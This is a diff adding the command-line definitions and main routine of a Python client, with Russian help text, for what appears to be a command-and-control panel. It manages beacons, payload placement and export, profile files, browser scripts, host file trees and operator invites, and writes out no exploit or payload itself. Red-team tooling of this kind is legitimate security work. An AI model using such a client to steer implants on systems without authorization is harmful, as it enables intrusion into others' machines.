+    tool = leaf(commands, "unload", "выгрузить у маяка команду", cmd_command_unload)
+    tool.add_argument("id", type=int, help="номер из command loaded")
+    leaf(commands, "disable-list", "запреты команд в операции", cmd_command_disable_list)
+    tool = leaf(commands, "disable-add", "запретить команду для участников операции", cmd_command_disable_add)
+    tool.add_argument("--profile", required=True, help="имя профиля запретов")
+    tool.add_argument("--type", required=True, help="тип нагрузки")
+    tool.add_argument("--command", required=True)
+    tool = leaf(commands, "disable-remove", "снять запрет команды", cmd_command_disable_remove)
+    tool.add_argument("id", type=int)
+
+    # нагрузки: где побывали, проверки, экспорт
+    tool = leaf(payload, "host-list", "где побывала нагрузка", cmd_payload_host_list)
+    tool.add_argument("--payload", type=int, help="идентификатор нагрузки (число)")
+    tool.add_argument("--host", dest="host_name", help="имя узла")
+    tool.add_argument("--limit", type=int, default=200)
+    tool = leaf(payload, "host-add", "отметить, что нагрузка размещена на узле", cmd_payload_host_add)
+    tool.add_argument("--payload", required=True, help="идентификатор нагрузки")
+    tool.add_argument("--host", dest="host_name", required=True)
+    tool = leaf(payload, "host-remove", "убрать отметку о размещении", cmd_payload_host_remove)
+    tool.add_argument("id", type=int)
+    tool = leaf(
+        payload, "extra", "IOC, образец сообщения, проверки конфигурации, шаги сборки", cmd_payload_extra
+    )
+    tool.add_argument("uuid", help="идентификатор нагрузки")
+    tool.add_argument("--only", action="append", help="только раздел: ioc, sample, check, redirect, steps")
+    tool = leaf(payload, "export", "конфигурация нагрузки для переноса", cmd_payload_export)
+    tool.add_argument("uuid", help="идентификатор нагрузки")
+    leaf(payload, "wrapper-list", "типы-обёртки", cmd_wrapper_list)
+
+    # файлы профиля и именованные наборы параметров
+    tool = leaf(profile, "file-list", "файлы в контейнере профиля", cmd_profile_file_list)
+    tool.add_argument("name", help="имя профиля")
+    tool = leaf(profile, "file-read", "прочитать файл в контейнере профиля", cmd_profile_file_read)
+    tool.add_argument("name", help="имя профиля")
+    tool.add_argument("path", help="путь к файлу, например config.json")
+    tool = leaf(profile, "file-write", "записать файл в контейнер профиля", cmd_profile_file_write)
+    tool.add_argument("name", help="имя профиля")
+    tool.add_argument("path", help="путь к файлу")
+    tool.add_argument("--local", required=True, help="файл на диске")
+    tool = leaf(profile, "file-remove", "удалить файл в контейнере профиля", cmd_profile_file_remove)
+    tool.add_argument("name", help="имя профиля")
+    tool.add_argument("path", help="путь к файлу")
+    tool = leaf(profile, "instance-list", "именованные наборы параметров профилей", cmd_profile_instance_list)
+    tool.add_argument("--profile", help="имя профиля")
+    tool.add_argument("--name", help="имя набора")
+    tool.add_argument("--limit", type=int, default=200)
+    tool = leaf(profile, "instance-add", "сохранить набор параметров профиля", cmd_profile_instance_add)
+    tool.add_argument("--profile", required=True, help="имя профиля")
+    tool.add_argument("--name", help="имя набора (без имени панель хранит параметры только у нагрузки)")
+    tool.add_argument("--params", help="объект JSON с параметрами")
+    tool.add_argument("--set", action="append", help="параметр K=V, дополняет --params")
+    tool = leaf(profile, "instance-remove", "удалить набор параметров", cmd_profile_instance_remove)
+    tool.add_argument("name", help="имя набора")
+    tool = leaf(profile, "export", "конфигурация маяка для переноса", cmd_profile_export)
+    tool.add_argument("callback", type=int, help="номер маяка")
+    tool = leaf(profile, "import", "создать маяк из выгруженной конфигурации", cmd_profile_import)
+    tool.add_argument("--file", help="файл JSON с конфигурацией (поле config из profile export)")
+    tool.add_argument("--json", help="конфигурация объектом JSON")
+    tool = leaf(
+        profile, "instance-import", "импортировать набор параметров профиля", cmd_profile_instance_import
+    )
+    tool.add_argument("--profile", required=True, help="имя профиля")
+    tool.add_argument("--name", required=True, help="имя набора")
+    tool.add_argument("--file", help="файл JSON с параметрами набора")
+    tool.add_argument("--json", help="параметры набора объектом JSON")
+
+    # браузерные скрипты и прочее
+    browser = branch("browser", "скрипты браузера маяка")
+    leaf(
+        browser,
+        "container-list",
+        "контейнеры особых браузеров (для browser export)",
+        cmd_browser_container_list,
+    )
+    tool = leaf(browser, "script-list", "скрипты по типам нагрузок", cmd_browser_script_list)
+    tool.add_argument("--type", help="тип нагрузки")
+    tool.add_argument("--limit", type=int, default=200)
+    tool = leaf(browser, "script-add", "скрипт для команды; свой заменяется", cmd_browser_script_add)
+    tool.add_argument("--type", required=True, help="тип нагрузки")
+    tool.add_argument("--command", required=True, help="команда, к которой относится скрипт")
+    script_source = tool.add_mutually_exclusive_group(required=True)
+    script_source.add_argument("--script", help="текст скрипта")
+    script_source.add_argument("--file", help="файл со скриптом")
+    tool = leaf(
+        browser,
+        "script-update",
+        "изменить текст скрипта или включён ли он для всех операций",
+        cmd_browser_script_update,
+    )
+    tool.add_argument("id", type=int, help="номер из browser script-list")
+    source = tool.add_mutually_exclusive_group()
+    source.add_argument("--script", help="новый текст скрипта")
+    source.add_argument("--file", help="файл с новым текстом скрипта")
+    switch = tool.add_mutually_exclusive_group()
+    switch.add_argument("--activate", action="store_true", help="включить для всех операций")
+    switch.add_argument("--inactive", action="store_true", help="выключить для всех операций")
+    tool = leaf(browser, "script-remove", "удалить скрипт", cmd_browser_script_remove)
+    tool.add_argument("id", type=int)
+    tool = leaf(
+        browser,
+        "export",
+        "функция-обёртка браузерной операции; нужен контейнер особых браузеров (browser container-list)",
+        cmd_browser_export,
+    )
+    tool.add_argument("--callback-group", required=True)
+    tool.add_argument("--host", dest="host_name", required=True)
+    tool.add_argument("--path", required=True)
+    tool.add_argument("--tree-type", required=True)
+
+    tool = leaf(file, "tree", "файловое дерево узлов маяков", cmd_file_tree)
+    tool.add_argument("--callback", type=int)
+    tool.add_argument("--host", dest="host_name", help="узел")
+    tool.add_argument("--type", help="тип дерева (по умолчанию file)")
+    tool.add_argument("--all", action="store_true", help="вместе с удалёнными записями")
+    tool.add_argument("--path", help="родительский путь (по умолчанию /)")
+    tool.add_argument("--limit", type=int, default=500)
+    tool = leaf(file, "delete", "удалить файлы из панели", cmd_file_delete)
+    tool.add_argument("ids", type=int, nargs="+", help="номера файлов из file list")
+
+    leaf(
+        branch("translation", "контейнеры трансляции"), "list", "контейнеры трансляции", cmd_translation_list
+    )
+    service = branch("service", "сервисы-потребители: журналирование, вебхуки, триггеры, вход")
+    leaf(service, "list", "сервисы-потребители экземпляра", cmd_service_list)
+    for kind, about in (("log", "пробная запись в журнал"), ("webhook", "пробное сообщение вебхуку")):
+        tool = leaf(service, f"test-{kind}", about, cmd_service_test)
+        tool.set_defaults(kind=kind)
+        tool.add_argument(
+            "type",
+            help="вид события: " + ", ".join(SERVICE_TYPES[kind]),
+        )
+    invite = branch("invite", "приглашения")
+    leaf(invite, "list", "ссылки-приглашения", cmd_invite_list)
+    tool = leaf(invite, "create", "создать приглашение", cmd_invite_create)
+    tool.add_argument("--name")
+    tool.add_argument("--role", help="роль: operator, spectator, readonly, operation_admin")
+    tool.add_argument("--short-code", help="короткий код ссылки")
+    tool.add_argument("--total", type=int, help="число использований")
+    tool = leaf(invite, "update", "изменить число использований", cmd_invite_update)
+    tool.add_argument("code", help="код приглашения (short_code из invite list)")
+    tool.add_argument("--total", type=int, required=True, help="новое число использований")
+    tool = leaf(task, "response-add", "добавить вывод к задаче от имени оператора", cmd_response_add)
+    tool.add_argument("task", type=int, help="номер задачи")
+    tool.add_argument("--text", required=True)
+    tool.add_argument("--error", action="store_true", help="пометить вывод как ошибку")
+
+    return parser
+
+
+def emit(action: str, data: dict[str, Any] | None, error: str | None) -> int:
+    envelope: dict[str, Any] = {"ok": error is None, "action": action}
+    if data is not None:
+        envelope["data"] = data
+    if error is not None:
+        envelope["error"] = error
+    print(json.dumps(envelope, ensure_ascii=False, indent=2))
+    return 0 if error is None else 1
+
+
+def _subcommands(parser: argparse.ArgumentParser) -> dict[str, argparse.ArgumentParser]:
+    """Подкоманды уровня: имя → их разборщик."""
+    for action in parser._actions:
+        if isinstance(action, argparse._SubParsersAction):
+            return dict(action.choices)
+    return {}
+
+
+def split_globals(argv: list[str], parser: argparse.ArgumentParser) -> list[str]:
+    """Общие флаги (подключение, --timeout) понимаются в любом месте команды: вперёд.
+
+    Флаг, которым команда обозначает своё (--host у payload host-add), остаётся команде.
+    """
+    front: list[str] = []
+    command: list[str] = []
+    level: argparse.ArgumentParser = parser
+    owned: set[str] = set()
+    index = 0
+    while index < len(argv):
+        item = argv[index]
+        if item not in owned and item in GLOBAL_WITH_VALUE and index + 1 < len(argv):
+            front.extend(argv[index : index + 2])
+            index += 2
+        elif item not in owned and item in GLOBAL_FLAGS:
+            front.append(item)
+            index += 1
+        else:
+            command.append(item)
+            deeper = _subcommands(level).get(item)
+            if deeper is not None:
+                level = deeper
+                owned.update(option for action in deeper._actions for option in action.option_strings)
+            index += 1
+    return [*front, *command]
+
+
+def main(argv: list[str] | None = None) -> int:
+    argv = list(sys.argv[1:] if argv is None else argv)
+    parser = build_parser()
+    args = parser.parse_args(split_globals(argv, parser))
+    try:
+        panel = connect(args)
+        data = args.handler(panel, args)
+    except ToolError as error:
+        return emit(f"{args.group} {args.action}", None, str(error))
+    except json.JSONDecodeError as error:
+        return emit(f"{args.group} {args.action}", None, f"JSON записан неверно: {error}")
+    except KeyError as error:
+        return emit(f"{args.group} {args.action}", None, f"в ответе панели нет поля {error}")
+    except IndexError as error:
+        return emit(f"{args.group} {args.action}", None, f"неожиданный ответ панели: {error}")
+    return emit(f"{args.group} {args.action}", data, None)
+
+
+if __name__ == "__main__":
+    sys.exit(main())
